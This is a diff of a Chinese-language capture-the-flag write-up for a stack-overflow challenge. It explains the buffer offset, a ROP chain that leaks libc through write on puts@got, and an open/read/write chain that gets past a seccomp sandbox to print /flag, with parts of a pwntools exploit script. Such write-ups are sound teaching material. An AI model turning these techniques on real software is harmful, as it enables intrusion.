@@ -1,8 +1,8 @@
 # draft 题解
 
-这题看着像个普通记事本，贴一段长的就露馅了。
+draft 是个离线记事本，输入一段长文本就会崩。崩之前它会把缓冲区前 0x40 字节打印出来——这个“诊断”既是崩溃的原因，也是后面泄漏 libc 的入口。
 
-## 附件
+先看保护：
 
 ```
 $ checksec --file=draft
@@ -15,13 +15,13 @@ $ checksec --file=draft
     Stripped:   No
 ```
 
-没 canary，栈随便写；NX 开着，不能塞 shellcode，得 ROP。这题没 strip，`vuln`、`setup_seccomp` 这些函数名都在。
+没 canary，栈溢出可以直接改返回地址；NX 开着，不能塞 shellcode，只能 ROP；No PIE 让 gadget 和 GOT 的地址都是固定的。这题没 strip，`vuln`、`setup_seccomp` 这些名字都在。
 
 ![checksec](images/01-checksec.png)
 
 *图 1*
 
-正常记一条：
+正常记一条笔记，它会提示校验通过。输入超过 0x40 字节，走的是另一条分支：先打印「[诊断] 超出缓冲区，校验失败，转储现场：」，然后把缓冲区前 0x40 字节原样写出来，再补一个换行。
 
 ```
 笔记 v0.9  ·  离线 · 单文件
@@ -34,8 +34,6 @@ note> 买牛奶
 [诊断] 校验通过，草稿已归档。
 ```
 
-粘一大段：
-
 ```
 note> AAAAAAAA...（超过 0x40）
 
@@ -44,7 +42,7 @@ note> AAAAAAAA...（超过 0x40）
 AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
 ```
 
-超过 `0x40` 就走告警分支，把缓冲区前 `0x40` 字节吐出来，然后崩。Ghidra 里这个函数是：
+Ghidra 里这个函数长这样：
 
 ![vuln](images/02-vuln-ghidra.png)
 
@@ -52,11 +50,7 @@ AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
 
 `local_58` 是缓冲区，`local_10` 是 `read` 的返回值。超过 0x40 走 else，`write(1, buf, 0x40)` 之后再补一个换行。
 
-写 exp 时注意：告警分支固定输出 0x40 字节现场 + 一个换行，这两个都得先吃掉，不然后面解析全错位。
-
-## 偏移是 88，不是 72
-
-反汇编里 `read` 写的是 `rbp-0x50` 那块，不是 `rbp-0x40`。多了个 `ssize_t n` 局部变量，编译器把 `buf` 挪到了 `rbp-0x50`，`n` 放在 `rbp-0x8`：
+这里有个容易看错的地方：源码里缓冲区写的是 `char buf[0x40]`，但反汇编里 `read` 的目标是 `rbp-0x50`，不是 `rbp-0x40`。原因是函数里还有个 `ssize_t n` 接 `read` 的返回值，编译器把 `n` 放在 `rbp-0x8`，`buf` 就被挪到了 `rbp-0x50`：
 
 ```
 4012dd: push   %rbp
@@ -69,11 +63,9 @@ AAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAAA
 401370: ret
 ```
 
-所以偏移是 `0x50 + 8 = 88`。
+所以从 `buf` 开头到返回地址是 `0x50 + 8 = 88` 字节，不是 `0x40 + 8 = 72`。按 72 写 exp 的话返回地址只盖到一半，程序会在 `leave` 时跳到垃圾地址。
 
-## 沙箱：execve 被禁
-
-程序里没有 `system`：
+再往下就撞上沙箱了。程序里没有 `system`：
 
 ```
 $ objdump -R draft | grep -Ei 'system|execve|open'
@@ -89,9 +81,7 @@ BPF_STMT(BPF_RET | BPF_K, SECCOMP_RET_KILL_PROCESS),
 
 只能走 ORW：`open` → `read` → `write`。
 
-## 先泄 libc
-
-程序调过 `puts`，GOT 里就是 libc 里 `puts` 的真实地址。用 ROP 调一次 `write(1, puts@got, 8)`：
+第一步还是先泄 libc。程序调过 `puts`，GOT 里就是 libc 里 `puts` 的真实地址，用 ROP 调一次 `write(1, puts@got, 8)` 打出来。用 `write` 而不是 `puts` 的原因很实际：`puts` 遇到 `\x00` 就停，libc 地址里随便一个 `0x00` / `0x0a` 就把泄漏截短了；`write` 按长度输出，正好 8 字节。
 
 ```
 padding(88) + pop_rdi + 1
@@ -100,8 +90,6 @@ padding(88) + pop_rdi + 1
             + write@plt
             + main
 ```
-
-用 `write` 不用 `puts`：`puts` 遇到 `\x00` 就停，libc 地址里随机一个 `0x00` / `0x0a` 就把泄漏截短了。`write` 按长度输出，正好 8 字节。
 
 ```
 $ ROPgadget --binary draft | grep -E 'pop (rdi|rsi|rdx)'
@@ -121,7 +109,7 @@ $ objdump -R draft | grep puts
 
 *图 3*
 
-泄漏在「转储现场」那行后面：
+泄漏在「转储现场」那行后面，先吃掉固定的 0x40 字节转储和一个换行，再读 8 字节：
 
 ```python
 io.recvuntil("[诊断] 超出缓冲区，校验失败，转储现场：".encode())
@@ -135,7 +123,7 @@ libc.address = leak - libc.symbols['puts']
 
 *图 4*
 
-## ORW
+拿到 libc 基址之后，第二次溢出直接搭 ORW 链：`read` 把 `/flag\0` 写进 `.bss` 的 `0x404800`，`open` 打开它，`read` 读到同一块，`write` 打到 stdout。`open` 正常返回 3。
 
 ```
 padding(88)
@@ -159,13 +147,9 @@ padding(88)
 + exit
 ```
 
-暂存区用 `0x404800`，在 `.bss` 那一页里，可写。`open` 正常返回 3。
+两个坑都很具体：路径不能用 `sendline`，`"/flag\n"` 里带换行 `open` 会失败，要 `send(b"/flag\x00")` 正好 6 字节；第二次溢出同样会先转储 0x40 字节，发完 payload 要先吃掉再发路径。
 
-路径千万别用 `sendline`：`"/flag\n"` 里带换行，`open` 直接失败。要 `send(b"/flag\x00")`，正好 6 字节。
-
-第二次溢出同样会先转储 0x40 字节，发完 payload 也要先吃掉再发路径。
-
-## exp
+完整 exp：
 
 ```python
 import time
@@ -255,7 +239,7 @@ io.send(b"/flag\x00")
 print(io.recvall(timeout=3).decode(errors="replace"), end='')
 ```
 
-## 跑一下
+跑一下：
 
 ```
 $ cd source && python3 ../writeup/solve.py
@@ -269,4 +253,4 @@ flag{local_test_flag}
 
 *图 5*
 
-回跳 `main` 这步不能省：泄完 libc 程序就返回了，没有第二次机会。
+最后回跳 `main` 那步不能省：泄完 libc 程序就返回了，没有第二次输入机会。
